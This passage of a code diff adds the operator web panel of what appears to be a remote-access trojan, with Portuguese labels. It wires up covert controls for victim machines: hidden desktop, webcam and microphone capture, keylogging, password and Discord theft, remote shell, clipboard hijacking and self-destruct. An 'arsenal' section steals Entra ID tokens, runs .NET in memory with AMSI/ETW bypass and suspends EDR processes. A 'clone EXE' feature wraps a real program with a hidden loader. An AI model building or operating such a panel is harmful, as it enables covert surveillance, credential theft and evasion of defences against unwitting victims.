+              <h3 style="margin:0 0 6px">PRT / Entra ID</h3>
+              <p class="dim" style="margin:0 0 8px">Gera nonce via ROADtools e executa aad_prt_bof na sessao do usuario. Requer maquina Entra joined/hybrid/registered.</p>
+              <button class="iconbtn" id="prtInitBtn">solicitar PRT</button>
+              <div class="dim" id="prtStatus" style="font-size:11px;margin:6px 0"></div>
+              <textarea id="prtCookie" placeholder="cole aqui o PRT cookie para trocar por tokens" style="width:100%;min-height:58px;margin:4px 0"></textarea>
+              <input id="prtTenant" placeholder="tenant (opcional para o exchange)" style="width:100%;margin:4px 0">
+              <button class="iconbtn" id="prtExchangeBtn">trocar cookie</button>
+            </div>
+            <div style="border:1px solid var(--line);border-radius:12px;padding:12px">
+              <h3 style="margin:0 0 6px">.NET em memoria</h3>
+              <p class="dim" style="margin:0 0 8px">CLR loader (InlineExecute-Assembly BOF). Roda .NET exe/dll sem gravar no disco e captura stdout.</p>
+              <input type="file" id="asmFile" accept=".exe,.dll" style="max-width:100%">
+              <input id="asmArgs" placeholder="argumentos (ex: /domain:LAB /user:...) " style="width:100%;margin:6px 0">
+              <label class="dim" style="display:inline-block;margin-right:10px"><input type="checkbox" id="asmAmsi"> AMSI bypass</label>
+              <label class="dim" style="display:inline-block;margin-right:10px"><input type="checkbox" id="asmEtw"> ETW bypass</label>
+              <label class="dim"><input type="checkbox" id="asmMain"> Main() sem args</label>
+              <div style="margin-top:6px"><button class="iconbtn" id="asmBtn">executar assembly</button></div>
+            </div>
+            <div style="border:1px solid var(--line);border-radius:12px;padding:12px">
+              <h3 style="margin:0 0 6px">ADCS</h3>
+              <p class="dim" style="margin:0 0 8px">adcs_request BOF (certificado de usuario/maquina). Certipy v5.1.0 instalado no VPS para ENUM/ESC/relay.</p>
+              <input id="adcsCa" placeholder="CA (ex: LAB\LAB-CA)" style="width:100%;margin:4px 0">
+              <input id="adcsTemplate" placeholder="template (ex: User)" style="width:100%;margin:4px 0">
+              <input id="adcsSubject" placeholder="subject (opcional)" style="width:100%;margin:4px 0">
+              <input id="adcsAlt" placeholder="alt name (opcional)" style="width:100%;margin:4px 0">
+              <input id="adcsUrl" placeholder="alt URL (opcional)" style="width:100%;margin:4px 0">
+              <label class="dim"><input type="checkbox" id="adcsInstall"> instalar</label>
+              <label class="dim" style="margin-left:10px"><input type="checkbox" id="adcsMachine"> maquina</label>
+              <label class="dim" style="margin-left:10px"><input type="checkbox" id="adcsApp"> app policy</label>
+              <label class="dim" style="margin-left:10px"><input type="checkbox" id="adcsDns"> DNS</label>
+              <div style="margin-top:6px"><button class="iconbtn" id="adcsBtn">solicitar certificado</button></div>
+            </div>
+            <div style="border:1px solid var(--line);border-radius:12px;padding:12px">
+              <h3 style="margin:0 0 6px">EDR-Freeze</h3>
+              <p class="dim" style="margin:0 0 8px">Suspende o PID alvo por N ms via WerFaultSecure, sem BYOVD. O binario e enviado para Public\\EDRFreeze.exe. Requer admin e alvo compativel.</p>
+              <input id="edrPid" type="number" placeholder="PID do EDR/AV" style="width:100%;margin:4px 0">
+              <input id="edrSleep" type="number" value="3000" placeholder="ms" style="width:100%;margin:4px 0">
+              <div style="margin-top:6px"><button class="iconbtn" id="edrBtn">congelar</button></div>
+            </div>
+          </div>
+          <div class="dim" id="arsenalState" style="margin-top:10px;font-size:11px"></div>
+          <pre id="arsenalOut" style="margin-top:8px;padding:10px;border:1px solid var(--line);border-radius:10px;background:#0b1220;max-height:420px;overflow:auto;white-space:pre-wrap;word-break:break-word"></pre>
+        </div>
+      </section>
+    </div>
+  </div>
+</div>
+
+<div id="tvModo" style="display:none;position:fixed;inset:0;background:#05070c;z-index:9999;overflow:auto;padding:14px">
+  <div style="display:flex;align-items:center;gap:10px;margin-bottom:10px">
+    <b style="font-size:16px">MODO TV</b>
+    <span class="dim" id="tvContagem"></span>
+    <div class="spacer" style="flex:1"></div>
+    <span class="dim" style="font-size:11px">ESC ou clique fora fecha</span>
+    <button class="iconbtn" id="tvFechar">fechar</button>
+  </div>
+  <div id="tvMapaWrap" style="border:1px solid var(--line);border-radius:12px;overflow:hidden;margin-bottom:10px;background:#0b1220">
+    <svg id="tvMapa" viewBox="0 0 720 280" preserveAspectRatio="xMidYMid meet"
+         style="display:block;width:100%;height:auto"></svg>
+  </div>
+  <div id="tvGrid" style="display:grid;grid-template-columns:repeat(auto-fill,minmax(260px,1fr));gap:10px"></div>
+</div>
+
+<!-- menu de contexto -->
+<div class="ctx" id="ctx">
+  <div class="head" id="ctxHead">maquina</div>
+  <button data-act="manager"><span class="k">&#9881;</span> Manager<span class="spacer"></span></button>
+      <button data-act="update"><span class="k">&#8635;</span> Atualizar alvo</button>
+  <button data-act="desktop"><span class="k">&#128421;</span> Remote Desktop</button>
+ <button data-act="pivot"><span class="k">P</span> Pivot SOCKS5</button>
+  <button data-act="hvnc"><span class="k">H</span> HVNC (oculto)</button>
+  <button data-act="clip"><span class="k">$</span> Clipper</button>
+  <button data-act="replay"><span class="k">R</span> Replay</button>
+  <button data-act="tools"><span class="k">F</span> Ferramentas</button>
+  <button data-act="cam"><span class="k">&#128247;</span> Remote Cam</button>
+  <button data-act="mic"><span class="k">&#127908;</span> Microphone</button>
+  <button data-act="passwords"><span class="k">&#128273;</span> Get Passwords</button>
+  <button data-act="keylog"><span class="k">&#9000;</span> Keylogger</button>
+  <button data-act="shell"><span class="k">&gt;_</span> Remote Shell</button>
+  <button data-act="powershell"><span class="k">PS</span> PowerShell</button>
+  <button data-act="proc"><span class="k">&#9776;</span> Process Manager</button>
+  <button data-act="reg"><span class="k">&#128295;</span> Registry</button>
+  <button data-act="chat"><span class="k">&#9993;</span> Open Chat</button>
+  <button data-act="discord"><span class="k">D</span> Login Discord</button>
+  <button data-act="info"><span class="k">&#8505;</span> Info</button>
+  <div class="sep"></div>
+  <button data-act="folder"><span class="k">&#128193;</span> Open Folder</button>
+  <button data-act="remove" class="danger"><span class="k">&#10005;</span> Remover</button>
+  <button data-act="selfdestruct" class="danger"><span class="k">&#9888;</span> Autodestruir no alvo</button>
+</div>
+
+<!-- remote desktop -->
+<div class="sheet" id="rdSheet">
+  <div class="win">
+    <header>
+      <b>Remote Desktop</b><span class="tag" id="rdWho"></span>
+      <div class="right">
+        <span class="tag" id="rdFps">0 fps</span>
+        <span class="tag" id="rdState">â€”</span>
+        <select id="rdScale" title="escala do video" style="background:#0b0f16;color:#cbd5e1;border:1px solid rgba(255,255,255,.14);border-radius:8px;padding:4px 6px;font-size:12px">
+          <option value="1">100%</option>
+          <option value="0.75" selected>75%</option>
+          <option value="0.5">50%</option>
+          <option value="0.35">35%</option>
+        </select>
+        <select id="rdRate" title="quadros por segundo" style="background:#0b0f16;color:#cbd5e1;border:1px solid rgba(255,255,255,.14);border-radius:8px;padding:4px 6px;font-size:12px">
+          <option value="10">10 fps</option>
+          <option value="20" selected>20 fps</option>
+          <option value="30">30 fps</option>
+          <option value="45">45 fps</option>
+        </select>
+        <select id="rdMon" title="monitor" style="background:#0b0f16;color:#cbd5e1;border:1px solid rgba(255,255,255,.14);border-radius:8px;padding:4px 6px;font-size:12px">
+          <option value="0">monitor 1</option>
+          <option value="1">monitor 2</option>
+          <option value="2">monitor 3</option>
+        </select>
+        <span class="tag">qualidade</span>
+        <input type="range" id="rdQuality" min="20" max="95" value="62">
+        <button class="iconbtn" id="rdRtc" title="transportar video e input por WebRTC (DataChannel)">WebRTC</button>
+        <button class="iconbtn" id="rdFull">tela cheia</button>
+        <button class="iconbtn danger" id="rdStop">parar</button>
+        <button class="iconbtn" id="rdClose">fechar</button>
+      </div>
+    </header>
+    <div class="stage"><img id="rdImg" tabindex="0" alt="tela remota"></div>
+    <div class="bar">
+      <span>clique na imagem para focar â€” teclado e mouse vao para o alvo (sem atraso pelo canal ao vivo)</span>
+      <span class="spacer"></span>
+      <span id="rdInfo">â€”</span>
+    </div>
+  </div>
+</div>
+
+<!-- webcam -->
+<div class="sheet" id="camSheet">
+  <div class="win">
+    <header><b>Remote Cam</b><span class="tag" id="camWho"></span>
+      <div class="right">
+        <span class="tag" id="camFps">â€”</span>
+        <button class="iconbtn" id="camShot">salvar foto</button>
+        <button class="iconbtn" id="camStop">parar</button>
+        <button class="iconbtn" id="camClose">fechar</button>
+      </div>
+    </header>
+    <div class="stage"><img id="camImg" alt="webcam"></div>
+    <div class="bar"><span id="camInfo">capturando</span></div>
+  </div>
+</div>
+
+<!-- microfone -->
+<div class="sheet" id="micSheet">
+  <div class="win" style="width:min(700px,96vw)">
+    <header><b>Microphone</b><span class="tag" id="micWho"></span>
+      <div class="right">
+        <span class="tag" id="micRate">â€”</span>
+        <button class="iconbtn" id="micSave">salvar wav</button>
+        <button class="iconbtn primary" id="micLive">ao vivo</button>
+        <button class="iconbtn" id="micClose">fechar</button>
+      </div>
+    </header>
+    <div style="padding:20px">
+      <div style="height:10px;border-radius:6px;background:rgba(255,255,255,.07);overflow:hidden">
+        <div id="micLevel" style="height:100%;width:0%;background:linear-gradient(90deg,#60a5fa,#3b82f6);transition:width .08s"></div>
+      </div>
+      <canvas id="micWave" width="660" height="96"
+              style="width:100%;margin-top:12px;border-radius:10px;background:rgba(3,5,9,.62)"></canvas>
+      <div class="dim" id="micInfo" style="margin-top:10px;font-size:12px">parado</div>
+    </div>
+  </div>
+</div>
+
+<!-- gerenciador de arquivos -->
+<div class="sheet" id="fmSheet">
+  <div class="win">
+    <header><b>Manager</b><span class="tag" id="fmWho"></span>
+      <div class="right">
+        <button class="iconbtn" id="fmBack" title="voltar">&#8592;</button>
+        <button class="iconbtn" id="fmFwd" title="avancar">&#8594;</button>
+        <button class="iconbtn" id="fmUp">subir</button>
+        <button class="iconbtn" id="fmRoot">raiz</button>
+        <button class="iconbtn" id="fmMkdir">nova pasta</button>
+        <button class="iconbtn" id="fmClose">fechar</button>
+      </div>
+    </header>
+    <div class="fm">
+      <div class="crumb"><span id="fmCrumb">/</span></div>
+      <div class="list" id="fmList"><div class="empty">carregando</div></div>
+    </div>
+  </div>
+</div>
+
+<!-- shell / powershell -->
+<div class="sheet" id="shSheet">
+  <div class="win" style="width:min(900px,96vw)">
+    <header><b id="shTitle">Remote Shell</b><span class="tag" id="shWho"></span>
+      <div class="right">
+        <button class="iconbtn" id="shClear">limpar</button>
+        <button class="iconbtn" id="shClose">fechar</button>
+      </div>
+    </header>
+    <pre class="log" id="shOut" style="min-height:260px;max-height:46vh">â€”</pre>
+    <div style="display:flex;gap:8px;padding:12px 14px;border-top:1px solid var(--stroke)">
+      <input id="shIn" class="mono" placeholder="comando e Enter"
+             style="flex:1;padding:11px 12px;border-radius:9px;background:rgba(3,5,9,.7);border:1px solid var(--stroke);color:#eaf0f8;outline:none;font:12.5px ui-monospace,Consolas,monospace">
+      <button class="iconbtn primary" id="shRun">executar</button>
+    </div>
+  </div>
+</div>
+
+<!-- processos -->
+<div class="sheet" id="procSheet">
+  <div class="win" style="width:min(980px,96vw)">
+    <header><b>Process Manager</b><span class="tag" id="procWho"></span>
+      <div class="right">
+        <button class="iconbtn" id="procRefresh">atualizar</button>
+        <button class="iconbtn" id="procClose">fechar</button>
+      </div>
+    </header>
+    <div class="scroll" id="procList" style="max-height:66vh"><div class="empty">carregando</div></div>
+  </div>
+</div>
+
+<!-- registro -->
+<div class="sheet" id="regSheet">
+  <div class="win" style="width:min(980px,96vw)">
+    <header><b>Registry</b><span class="tag" id="regWho"></span>
+      <div class="right">
+        <button class="iconbtn" id="regClose">fechar</button>
+      </div>
+    </header>
+    <div style="display:flex;gap:8px;padding:12px 14px;border-bottom:1px solid var(--stroke)">
+      <input id="regPath" class="mono" value="HKCU\Software\Microsoft\Windows\CurrentVersion\Run"
+             style="flex:1;padding:10px 12px;border-radius:9px;background:rgba(3,5,9,.7);border:1px solid var(--stroke);color:#eaf0f8;outline:none;font:12px ui-monospace,Consolas,monospace">
+      <button class="iconbtn primary" id="regLoad">abrir</button>
+    </div>
+    <div class="scroll" id="regList" style="max-height:52vh"><div class="empty">informe um caminho</div></div>
+    <div style="display:grid;grid-template-columns:1fr 1fr auto;gap:8px;padding:12px 14px;border-top:1px solid var(--stroke)">
+      <input id="regName" class="mono" placeholder="nome"
+             style="padding:10px 12px;border-radius:9px;background:rgba(3,5,9,.7);border:1px solid var(--stroke);color:#eaf0f8;outline:none;font:12px ui-monospace,Consolas,monospace">
+      <input id="regValue" class="mono" placeholder="valor"
+             style="padding:10px 12px;border-radius:9px;background:rgba(3,5,9,.7);border:1px solid var(--stroke);color:#eaf0f8;outline:none;font:12px ui-monospace,Consolas,monospace">
+      <button class="iconbtn primary" id="regSet">gravar</button>
+    </div>
+  </div>
+</div>
+
+<!-- keylogger ao vivo -->
+<div class="sheet" id="klSheet">
+  <div class="win" style="width:min(1000px,96vw)">
+    <header><b>Keylogger</b><span class="tag" id="klWho"></span>
+      <div class="right">
+        <span class="tag" id="klCount">0 teclas</span>
+        <button class="iconbtn" id="klDisk">disco: off</button>
+        <button class="iconbtn" id="klClear">limpar</button>
+        <button class="iconbtn" id="klSave">salvar</button>
+        <button class="iconbtn primary" id="klToggle">ligar</button>
+        <button class="iconbtn" id="klClose">fechar</button>
+      </div>
+    </header>
+    <div class="scroll" id="klList" style="max-height:56vh"><div class="empty">desligado</div></div>
+    <div style="padding:10px 14px;border-top:1px solid var(--stroke)">
+      <div class="dim" style="font-size:10.5px;letter-spacing:.14em;text-transform:uppercase;margin-bottom:6px">texto capturado</div>
+      <div id="klText" class="mono" style="max-height:90px;overflow:auto;font-size:12px;color:#c7d5e8;white-space:pre-wrap;word-break:break-word">â€”</div>
+    </div>
+  </div>
+</div>
+
+<!-- chat -->
+<div class="sheet" id="chatSheet">
+  <div class="win" style="width:min(640px,96vw)">
+    <header><b>Chat</b><span class="tag" id="chatWho"></span>
+      <div class="right"><button class="iconbtn" id="chatClose">fechar</button></div>
+    </header>
+    <div style="padding:16px">
+      <textarea id="chatText" rows="4" placeholder="mensagem que abre uma caixa de dialogo no alvo"></textarea>
+      <div style="display:flex;gap:8px;margin-top:10px;justify-content:flex-end">
+        <button class="iconbtn primary" id="chatSend">enviar</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- info -->
+<div class="sheet" id="infoSheet">
+  <div class="win" style="width:min(760px,96vw)">
+    <header><b>Info</b><span class="tag" id="infoWho"></span>
+      <div class="right"><button class="iconbtn" id="infoClose">fechar</button></div>
+    </header>
+    <pre class="log" id="infoBody">â€”</pre>
+  </div>
+</div>
+
+<!-- editor -->
+<div class="sheet" id="edSheet">
+  <div class="win">
+    <header><b id="edTitle">arquivo</b>
+      <div class="right">
+        <button class="iconbtn primary" id="edSave">salvar</button>
+        <button class="iconbtn" id="edClose">fechar</button>
+      </div>
+    </header>
+    <div style="padding:14px"><textarea id="edText" rows="18" spellcheck="false"></textarea></div>
+  </div>
+</div>
+
+<div class="toasts" id="toasts"></div>
+
+<script>
+(() => {
+'use strict';
+
+/* ------------------------------------------------ base */
+const params = new URLSearchParams(location.search);
+const token = params.get('token') || localStorage.getItem('twoplayers_token') || '';
+// ?tv=1 e lido AQUI: logo abaixo o replaceState apaga a query da URL.
+// O modo TV fica lembrado por 1 dia (localStorage), para sobreviver ao
+// replaceState e a um F5; fechar o TV limpa a marca.
+const TV_CHAVE = 'twoplayers_tv';
+function tv_lembrado() {
+  try {
+    const dado = JSON.parse(localStorage.getItem(TV_CHAVE) || 'null');
+    return Boolean(dado && dado.t && (Date.now() - dado.t) < 86400000);
+  } catch (erro) { return false; }
+}
+let pediuTv = params.get('tv') === '1' || tv_lembrado();
+if (params.get('tv') === '1') {
+  try { localStorage.setItem(TV_CHAVE, JSON.stringify({ t: Date.now() })); } catch (erro) { /* sem storage */ }
+}
+if (params.get('token')) {
+  localStorage.setItem('twoplayers_token', token);
+  history.replaceState(null, '', location.pathname);
+}
+const q = (p) => token ? p + (p.includes('?') ? '&' : '?') + 'token=' + encodeURIComponent(token) : p;
+
+async function api(path, method = 'GET', data = null) {
+  const options = { method, headers: {} };
+  if (data !== null) { options.body = JSON.stringify(data); options.headers['Content-Type'] = 'application/json'; }
+  const response = await fetch(q(path), options);
+  const type = response.headers.get('content-type') || '';
+  if (!response.ok) throw new Error((await response.text()).slice(0, 240) || response.statusText);
+  return type.includes('json') ? response.json() : response.text();
+}
+
+const $ = (id) => document.getElementById(id);
+const esc = (v) => String(v ?? '').replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;');
+
+function toast(message, kind = '') {
+  const box = $('toasts');
+  const el = document.createElement('div');
+  el.className = 'toast ' + kind;
+  el.textContent = message;
+  box.appendChild(el);
+  setTimeout(() => el.remove(), 4200);
+}
+
+// confirmacao sem window.confirm: em aba sem foco / iframe / webview o dialog
+// nativo e bloqueado e retorna false calado, o que fazia "remover" e
+// "autodestruir" parecerem mortos. Aqui o botao e o proprio toast.
+function askConfirm(message, onConfirm) {
+  const box = $('toasts');
+  if (!box) { onConfirm(); return; }
+  const el = document.createElement('div');
+  el.className = 'toast';
+  el.style.cssText = 'display:flex;align-items:center;gap:10px;max-width:420px;pointer-events:auto';
+  const text = document.createElement('span');
+  text.textContent = message;
+  const yes = document.createElement('button');
+  yes.textContent = 'confirmar';
+  yes.style.cssText = 'background:#dc2626;color:#fff;border:0;border-radius:8px;padding:6px 10px;cursor:pointer;font-size:12px;white-space:nowrap';
+  yes.onclick = () => { el.remove(); onConfirm(); };
+  const no = document.createElement('button');
+  no.textContent = 'nao';
+  no.style.cssText = 'background:transparent;color:#94a3b8;border:1px solid rgba(255,255,255,.2);border-radius:8px;padding:6px 10px;cursor:pointer;font-size:12px';
+  no.onclick = () => el.remove();
+  el.appendChild(text);
+  el.appendChild(yes);
+  el.appendChild(no);
+  box.appendChild(el);
+  setTimeout(() => el.remove(), 15000);
+}
+
+const state = { clients: [], selected: '', opens: [], filter: '', status: '', pais: '', multi: [], tab: 'machines',
+                rd: { active: false, timer: null, quality: 62, fps: 0, frames: 0 },
+                cam: { timer: null }, fm: { path: '' } };
+
+const client = () => state.clients.find((c) => c.id === state.selected) || null;
+
+/* ------------------------------------------------ comandos */
+// Comandos destrutivos usam um nonce de confirmacao emitido pelo servidor
+// (vinculado a alvo/tipo/payload e de uso unico), alem do dialogo local.
+const CONFIRM_REQUIRED = new Set([
+  'self_destruct', 'uninstall', 'power', 'migrate', 'clean', 'update',
+  'persist', 'hardening_config',
+]);
+async function queueCommand(target, type, payload = {}) {
+  const body = { client: target, type, payload };
+  if (CONFIRM_REQUIRED.has(type)) {
+    const confirmation = await api('/api/client/confirm', 'POST', { client: target, type, payload });
+    if (!confirmation || !confirmation.confirm) throw new Error('confirmacao recusada pelo servidor');
+    body.confirm = confirmation.confirm;
+  }
+  return api('/api/client/command', 'POST', body);
+}
+
+async function run(type, payload = {}, opts = {}) {
+  if (!state.selected) { toast('selecione uma maquina', 'err'); return null; }
+  try {
+    const queued = await queueCommand(state.selected, type, payload);
+    const id = queued.request_id;
+    if (!id) throw new Error('fila recusou');
+    const deadline = Date.now() + (opts.timeout || 45000);
+    while (Date.now() < deadline) {
+      const result = await api('/api/client/result?id=' + encodeURIComponent(id));
+      if (!result.pending) return result;
+      await new Promise((r) => setTimeout(r, 200));
+    }
+    if (!opts.quiet) toast(type + ': sem resposta', 'err');
+    return null;
+  } catch (error) {
+    if (!opts.quiet) toast(type + ': ' + error.message, 'err');
+    return null;
+  }
+}
+
+/* ------------------------------------------------ arsenal */
+function opsDecode(result) {
+  if (!result) return '';
+  if (result.output) return String(result.output);
+  if (result.hex) {
+    try {
+      const bytes = new Uint8Array((result.hex.match(/../g) || []).map((h) => parseInt(h, 16)));
+      let text = new TextDecoder('utf-8').decode(bytes);
+      if (text.includes('\u0000')) text = new TextDecoder('utf-16le').decode(bytes);
+      return text;
+    } catch (error) {
+      return String(result.hex);
+    }
+  }
+  if (result.error) return 'erro: ' + result.error;
+  return JSON.stringify(result, null, 2);
+}
+
+async function opsWait(id, timeout = 60000) {
+  const deadline = Date.now() + timeout;
+  while (Date.now() < deadline) {
+    const result = await api('/api/client/result?id=' + encodeURIComponent(id));
+    if (!result.pending) return result;
+    await new Promise((resolve) => setTimeout(resolve, 250));
+  }
+  throw new Error('sem resposta do alvo (timeout)');
+}
+
+function arsenalShow(label, result) {
+  const out = $('arsenalOut');
+  if (out) {
+    out.textContent = '=== ' + label + ' ===\n' + (opsDecode(result) || JSON.stringify(result, null, 2));
+    out.scrollTop = 0;
+  }
+  const stateBox = $('arsenalState');
+  if (stateBox) stateBox.textContent = label + ': ' + (result && result.ok ? 'ok' : 'falhou') + (result && result.error ? ' â€” ' + result.error : '');
+}
+
+function refreshArsenalTarget() {
+  const c = client();
+  const label = $('arsenalAlvo');
+  if (label) label.textContent = c ? `${c.name || c.id} â€” ${c.id}` : 'selecione uma maquina';
+}
+
+async function prtInit() {
+  if (!state.selected) { toast('selecione uma maquina', 'err'); return; }
+  const status = $('prtStatus');
+  try {
+    if (status) status.textContent = 'gerando nonce (roadrecon)...';
+    const init = await api('/api/prt/init', 'POST', { client: state.selected });
+    if (!init.ok) throw new Error(init.error || 'nonce falhou');
+    if (status) status.textContent = 'nonce recebido; executando aad_prt_bof...';
+    const queued = await queueCommand(state.selected, 'bof', { bof_b64: init.bof_b64, args_hex: init.args_hex });
+    const result = await opsWait(queued.request_id, 60000);
+    arsenalShow('PRT', result);
+    if (status) status.textContent = result.ok ? 'BOF executado' : 'falhou';
+    toast('PRT executado', result.ok ? 'ok' : 'err');
+  } catch (error) {
+    if (status) status.textContent = 'erro: ' + error.message;
+    toast('PRT: ' + error.message, 'err');
+  }
+}
+
+async function prtExchange() {
+  if (!state.selected) { toast('selecione uma maquina', 'err'); return; }
+  const cookie = ($('prtCookie') && $('prtCookie').value || '').trim();
+  if (!cookie) { toast('cole o PRT cookie no campo', 'err'); return; }
+  const status = $('prtStatus');
+  try {
+    if (status) status.textContent = 'trocando PRT por tokens (ROADtools)...';
+    const result = await api('/api/prt/exchange', 'POST', {
+      client: state.selected, cookie, tenant: ($('prtTenant') && $('prtTenant').value || '').trim(),
+    });
+    if (!result.ok) throw new Error(result.error || 'exchange falhou');
+    arsenalShow('PRT exchange', { ok: true, output: result.output });
+    if (status) status.textContent = 'exchange concluido';
+  } catch (error) {
+    if (status) status.textContent = 'erro: ' + error.message;
+    toast('PRT exchange: ' + error.message, 'err');
+  }
+}
+
+function readFileBase64(file) {
+  return new Promise((resolve, reject) => {
+    const reader = new FileReader();
+    reader.onload = () => resolve(String(reader.result || '').split(',')[1] || '');
+    reader.onerror = () => reject(new Error('falha ao ler o arquivo'));
+    reader.readAsDataURL(file);
+  });
+}
+
+async function runAssembly() {
+  if (!state.selected) { toast('selecione uma maquina', 'err'); return; }
+  const file = $('asmFile') && $('asmFile').files && $('asmFile').files[0];
+  if (!file) { toast('escolha um .exe/.dll .NET', 'err'); return; }
+  try {
+    const assembly_b64 = await readFileBase64(file);
+    const queued = await api('/api/ops/assembly', 'POST', {
+      client: state.selected,
+      assembly_b64,
+      args: ($('asmArgs') && $('asmArgs').value) || '',
+      amsi: Boolean($('asmAmsi') && $('asmAmsi').checked),
+      etw: Boolean($('asmEtw') && $('asmEtw').checked),
+      main: Boolean($('asmMain') && $('asmMain').checked),
+    });
+    if (!queued.ok) throw new Error(queued.error || 'assinatura falhou');
+    const result = await opsWait(queued.request_id, 90000);
+    arsenalShow('.NET ' + file.name, result);
+  } catch (error) {
+    toast('.NET: ' + error.message, 'err');
+    arsenalShow('.NET', { ok: false, error: error.message });
+  }
+}
+
+async function runAdcs() {
+  if (!state.selected) { toast('selecione uma maquina', 'err'); return; }
+  const ca = ($('adcsCa') && $('adcsCa').value || '').trim();
+  if (!ca) { toast('informe a CA', 'err'); return; }
+  try {
+    const queued = await api('/api/ops/adcs', 'POST', {
+      client: state.selected,
+      ca,
+      template: ($('adcsTemplate') && $('adcsTemplate').value) || '',
+      subject: ($('adcsSubject') && $('adcsSubject').value) || '',
+      altname: ($('adcsAlt') && $('adcsAlt').value) || '',
+      alturl: ($('adcsUrl') && $('adcsUrl').value) || '',
+      install: Boolean($('adcsInstall') && $('adcsInstall').checked),
+      machine: Boolean($('adcsMachine') && $('adcsMachine').checked),
+      add_app_policy: Boolean($('adcsApp') && $('adcsApp').checked),
+      dns: Boolean($('adcsDns') && $('adcsDns').checked),
+    });
+    if (!queued.ok) throw new Error(queued.error || 'BOF recusado');
+    const result = await opsWait(queued.request_id, 60000);
+    arsenalShow('ADCS', result);
+  } catch (error) {
+    toast('ADCS: ' + error.message, 'err');
+    arsenalShow('ADCS', { ok: false, error: error.message });
+  }
+}
+
+async function runEdrFreeze() {
+  if (!state.selected) { toast('selecione uma maquina', 'err'); return; }
+  const pid = Number($('edrPid') && $('edrPid').value);
+  const sleep = Number($('edrSleep') && $('edrSleep').value || 3000);
+  if (!Number.isInteger(pid) || pid <= 0) { toast('informe um PID valido', 'err'); return; }
+  try {
+    const queued = await api('/api/ops/edrfreeze', 'POST', { client: state.selected, pid, sleep_ms: sleep });
+    if (!queued.ok) throw new Error(queued.error || 'EDR-Freeze recusado');
+    const result = await opsWait(queued.request_id, sleep + 20000);
+    arsenalShow('EDR-Freeze pid=' + pid, result);
+  } catch (error) {
+    toast('EDR-Freeze: ' + error.message, 'err');
+    arsenalShow('EDR-Freeze', { ok: false, error: error.message });
+  }
+}
+
+async function openClone() {
+  let me;
+  try { me = await (await fetch('/api/me', { credentials: 'same-origin' })).json(); }
+  catch { toast('nao foi possivel ler o papel do login', 'err'); return; }
+  if (!me || (me.role !== 'root' && me.role !== 'tenant')) { toast('sem permissao para clonar', 'err'); return; }
+
+  let tenants = [];
+  if (me.role === 'root') {
+    try { tenants = (await api('/api/admin/tenants')).tenants || []; }
+    catch (error) { toast('nao foi possivel listar os logins: ' + error.message, 'err'); return; }
+    if (!tenants.length) { toast('crie um login antes de clonar', 'err'); return; }
+  }
+
+  const overlay = document.createElement('div');
+  overlay.style.cssText = 'position:fixed;inset:0;background:rgba(0,0,0,.68);z-index:100000;display:flex;align-items:center;justify-content:center;padding:16px';
+  const box = document.createElement('div');
+  box.style.cssText = 'background:#0f172a;border:1px solid #334155;border-radius:14px;width:min(560px,94vw);padding:18px;color:#e2e8f0;font:13px system-ui;box-shadow:0 24px 70px rgba(0,0,0,.6)';
+  const title = document.createElement('h3');
+  title.textContent = 'CLONAR EXE';
+  title.style.cssText = 'margin:0 0 8px;font-size:16px';
+  const note = document.createElement('p');
+  note.textContent = 'O arquivo gerado usa o nome e o Ã­cone do EXE enviado, abre o aplicativo original normalmente e inicia o loader do login em paralelo. Use somente em ambiente autorizado.';
+  note.style.cssText = 'margin:0 0 12px;color:#94a3b8;line-height:1.45';
+  const form = document.createElement('div');
+  form.style.cssText = 'display:flex;flex-direction:column;gap:10px';
+  let select = null;
+  if (me.role === 'root') {
+    const label = document.createElement('label');
+    label.textContent = 'Login/cliente que vai receber o clone';
+    label.style.cssText = 'color:#94a3b8;font-size:12px';
+    select = document.createElement('select');
+    select.style.cssText = 'width:100%;padding:9px;background:#070d18;border:1px solid #334155;border-radius:8px;color:#e2e8f0';
+    for (const t of tenants) {
+      const opt = document.createElement('option');
+      opt.value = t.id;
+      opt.textContent = (t.name || t.id) + ' Â· ' + (t.users || []).map((u) => u.username).join(', ');
+      select.appendChild(opt);
+    }
+    form.append(label, select);
+  }
+  const fileLabel = document.createElement('label');
+  fileLabel.textContent = 'EXE original (atÃ© 32 MB)';
+  fileLabel.style.cssText = 'color:#94a3b8;font-size:12px';
+  const file = document.createElement('input');
+  file.type = 'file';
+  file.accept = '.exe';
+  file.style.cssText = 'width:100%;padding:8px;background:#070d18;border:1px solid #334155;border-radius:8px;color:#e2e8f0';
+  form.append(fileLabel, file);
+  const status = document.createElement('div');
+  status.style.cssText = 'min-height:18px;color:#94a3b8;font-size:12px';
+  const actions = document.createElement('div');
+  actions.style.cssText = 'display:flex;gap:8px;justify-content:flex-end;margin-top:4px';
+  const cancel = document.createElement('button');
+  cancel.textContent = 'fechar';
+  cancel.className = 'iconbtn';
+  cancel.onclick = () => overlay.remove();
+  const go = document.createElement('button');
+  go.textContent = 'gerar clone';
+  go.className = 'iconbtn primary';
+  go.onclick = async () => {
+    const f = file.files && file.files[0];
+    if (!f) { status.textContent = 'escolha um .exe'; return; }
+    if (!/\.exe$/i.test(f.name)) { status.textContent = 'o arquivo precisa ser .exe'; return; }
+    if (f.size > 32 * 1024 * 1024) { status.textContent = 'arquivo maior que 32 MB'; return; }
+    go.disabled = true;
+    cancel.disabled = true;
+    try {
+      status.textContent = 'lendo o EXE original...';
+      const original_b64 = await readFileBase64(f);
+      status.textContent = 'montando o clone (Ã­cone + app + loader)...';
+      const body = { filename: f.name, original_b64 };
+      if (select) body.tenant = select.value;
+      const response = await fetch(q('/api/clone'), {
+        method: 'POST', credentials: 'same-origin',
+        headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(body),
+      });
+      if (!response.ok) {
+        let msg = 'falhou (' + response.status + ')';
+        try { const j = await response.json(); if (j && j.error) msg = j.error; } catch { /* binario/erro */ }
+        throw new Error(msg);
+      }
+      const blob = await response.blob();
+      const a = document.createElement('a');
+      a.href = URL.createObjectURL(blob);
+      a.download = f.name;
+      document.body.appendChild(a);
+      a.click();
+      a.remove();
+      URL.revokeObjectURL(a.href);
+      status.textContent = 'clone gerado: ' + f.name + ' (' + Math.round(blob.size / 1024) + ' KB)';
+      toast('clone gerado', 'ok');
+    } catch (error) {
+      status.textContent = 'erro: ' + error.message;
+      toast('clonar: ' + error.message, 'err');
+    } finally {
+      go.disabled = false;
+      cancel.disabled = false;
+    }
+  };
+  actions.append(cancel, go);
+  form.append(status, actions);
